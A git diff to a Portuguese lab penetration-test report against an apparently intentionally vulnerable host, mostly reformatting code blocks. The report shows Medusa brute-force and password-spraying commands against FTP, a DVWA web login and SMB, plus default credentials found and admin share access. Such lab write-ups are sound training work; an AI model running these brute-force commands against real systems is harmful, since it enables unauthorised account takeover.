@@ -124,9 +124,10 @@ PORT   STATE SERVICE VERSION\
 
 ### Confirmação manual de acesso via cliente FTP:
 
-```
-Comando: ftp 192.168.56.102 
-```\
+```bash
+ftp 192.168.56.102
+``` 
+
 Connected to 192.168.56.102.\
 220 (vsFTPd 2.3.4)\
 Name (192.168.56.102:tokimara): Anonymous\
@@ -153,7 +154,9 @@ cat saida-teste-medusa.txt | grep "ACCOUNT F"\
 
 ```bash
 Comando: ftp 192.168.56.102 
-```\
+
+``` 
+/
 Connected to 192.168.56.102.\
 220 (vsFTPd 2.3.4)\
 Name (192.168.56.102:tokimara): msfadmin\
@@ -165,9 +168,11 @@ Using binary mode to transfer files.\
 ftp> quit\
 221 Goodbye.\
 
-```
+```bash
 Comando: ftp 192.168.56.102 
-```\
+
+``` 
+/
 Connected to 192.168.56.102.\
 220 (vsFTPd 2.3.4)\
 Name (192.168.56.102:tokimara): user\
@@ -179,9 +184,11 @@ Using binary mode to transfer files.\
 ftp> quit\
 221 Goodbye.\
 
-```
+```bash
 Comando: ftp 192.168.56.102 
-```\
+
+``` 
+/
 Connected to 192.168.56.102.\
 220 (vsFTPd 2.3.4)\
 Name (192.168.56.102:tokimara): anonymous\
@@ -196,12 +203,12 @@ ftp> quit\
 2. Página de Login WEB (HTTP)
 
 Devido à ocorrência de muitos falsos positivos durante o teste HTTP, este relatório registra apenas a credencial confirmada como válida:\
-```
+```bash
 Comando: medusa -h 192.168.56.102 -U /root/users.txt -P /root/pass.txt -M http \
   -m PAGE:'/dvwa/login.php' \
   -m FORM:'username=^USERS^&password=^PASS^&Login=Login' \
   -m 'FAIL Login Failed' -t 6 -T 50
-``` \
+```
 2026-12-11 13:59:51 ACCOUNT FOUND: [http] Host: 192.168.56.102 User: admin Password: password [SUCCESS]\
 
 
@@ -242,9 +249,9 @@ user:[ftp] rid:[0x4be]\
 user:[tomcat55] rid:[0x4c4]\
 user:[sync] rid:[0x3f0]\
 user:[uucp] rid:[0x3fc]\
-
+```bash
 Comando: medusa -h 192.168.56.102 -U smb_users.txt -P senha_spray.txt -M smbnt -t 2 -t 50 \
-
+```
 2026-12-11 14:20:00 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 3, 2 complete) Password: 123456 (1 of 4 complete)\
 2026-12-11 14:20:00 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 3, 3 complete) Password: msfadmin (2 of 4 complete)\
 2026-12-11 14:20:00 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]\
@@ -253,9 +260,10 @@ Comando: medusa -h 192.168.56.102 -U smb_users.txt -P senha_spray.txt -M smbnt -
 Foi obtido acesso administrativo (ADMIN$ - Access Allowed) com a credencial msfadmin / msfadmin.
 
 ### Comprovação de Acesso com smbclient
-
+```bash
 Comando: smbclient -L \\192.168.56.102 -U msfadmin\
-
+```
+/
 Password for [WORKGROUP\msfadmin]:\
 
 	Sharename       Type      Comment\
